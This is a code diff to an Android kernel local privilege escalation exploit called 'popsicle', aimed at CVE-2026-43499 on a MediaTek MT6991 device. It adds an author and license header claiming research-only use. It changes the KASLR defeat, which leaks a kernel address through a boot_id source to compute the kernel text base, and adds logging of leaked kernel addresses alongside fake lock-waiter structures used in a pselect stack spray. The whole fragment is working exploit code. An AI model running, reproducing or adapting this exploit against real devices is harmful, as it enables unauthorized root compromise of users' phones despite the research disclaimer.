@@ -1,3 +1,11 @@
+/*
+ * 作者：酶游明 (Enzymeym)
+ * 酷安：Enzymeym
+ * 项目：popsicle - CVE-2026-43499 安卓本地提权漏洞利用
+ * 适配：T5M (dash) / MT6991 / Linux 6.6.118-android15
+ * 许可证：AGPL-3.0（GNU Affero General Public License v3），详见根目录 LICENSE
+ * 仅供安全研究与教育用途，禁止非法使用
+ */
 #include "common.h"
 
 #define SLIDE_MAX_ATTEMPTS 20
@@ -79,12 +87,12 @@ void prepare_slide_pselect_fdsets(fd_set *in, fd_set *out, fd_set *ex) {
     uint64_t value;
     const char *name;
   } words[] = {
-    {0, shift, SLIDE_LOGGERS_0_1, "tree_pc"},
+    {0, shift, SLIDE_BOOTID_LEAK_SOURCE, "tree_pc"},
     {1, shift, 0, "tree_right"},
     {2, shift, SLIDE_RANDOM_BOOT_ID_DATA, "tree_left"},
     {3, shift, FAKE_WAITER_PRIO, "tree_prio"},
     {4, shift, 0, "tree_deadline"},
-    {5, shift, SLIDE_LOGGERS_0_1, "pi_parent"},
+    {5, shift, SLIDE_BOOTID_LEAK_SOURCE, "pi_parent"},
     {6, shift, 0, "pi_right"},
     {7, shift, SLIDE_RANDOM_BOOT_ID_DATA, "pi_left"},
     {8, shift, FAKE_WAITER_PRIO, "pi_prio"},
@@ -143,6 +151,10 @@ void slide_pselect_stack_copy(void) {
   pr_info("slide pselect setup shift=%d page=%016zx fake_lock=%016zx "
           "fake_w0=%016zx fake_task=%016zx\n",
           PSELECT_WAITER_WORD_SHIFT, page_base, fake_lock, fake_w0, fake_task);
+  pr_info("slide LOGGERS=%016zx BOOTID_DATA=%016zx INIT_TASK=%016zx "
+          "NFULNL_LOGGER=%016zx\n",
+          SLIDE_LOGGERS_0_1, SLIDE_RANDOM_BOOT_ID_DATA,
+          SLIDE_INIT_TASK, SLIDE_NFULNL_LOGGER);
   pr_info("slide pselect before fd install nfds=%d\n", SLIDE_PSELECT_NFDS);
   open_slide_selected_fds(&in, &out, &ex, high_read);
   pr_info("slide pselect after fd install\n");
@@ -356,7 +368,7 @@ uint64_t slide_read_stext(void) {
     return 0;
   }
 
-  uint64_t off = p0_alias_image_offset(SLIDE_NFULNL_LOGGER);
+  uint64_t off = SLIDE_BOOTID_LEAK_VALUE_OFF;
   uint64_t stext = leaked - off;
   pr_success("slide boot_id_leaked_nfulnl_logger pid=%d value=%016llx stext=%016llx\n",
              getpid(), (unsigned long long)leaked, (unsigned long long)stext);
